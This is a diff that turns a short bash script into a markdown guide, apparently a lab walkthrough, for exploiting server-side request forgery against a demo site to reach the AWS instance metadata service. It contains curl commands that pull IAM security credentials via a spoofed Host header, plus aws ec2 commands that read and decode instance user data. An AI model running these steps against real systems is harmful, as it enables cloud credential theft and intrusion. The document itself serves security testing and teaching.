@@ -1,7 +1,10 @@
-#!/bin/bash
+# Testing SSRF against the instance metadata service
 
-# Ref: https://blog.christophetd.fr/abusing-aws-metadata-service-using-ssrf-vulnerabilities/
+Reference: https://blog.christophetd.fr/abusing-aws-metadata-service-using-ssrf-vulnerabilities/
 
+Replace the `<...>` placeholders before running the commands.
+
+```bash
 URL=ssrfdemo.getserverless.com.au
 curl -s http://${URL}/latest/meta-data/iam/security-credentials/ -H 'Host:169.254.169.254';echo
 # output e.g.
@@ -30,3 +33,4 @@ aws ec2 describe-instances --query 'Reservations[*].Instances[*]'
 aws ec2 describe-instance-attribute --instance-id <instance id> --attribute userData --region <region>
 
 echo <user data> | base64 --decode
+```
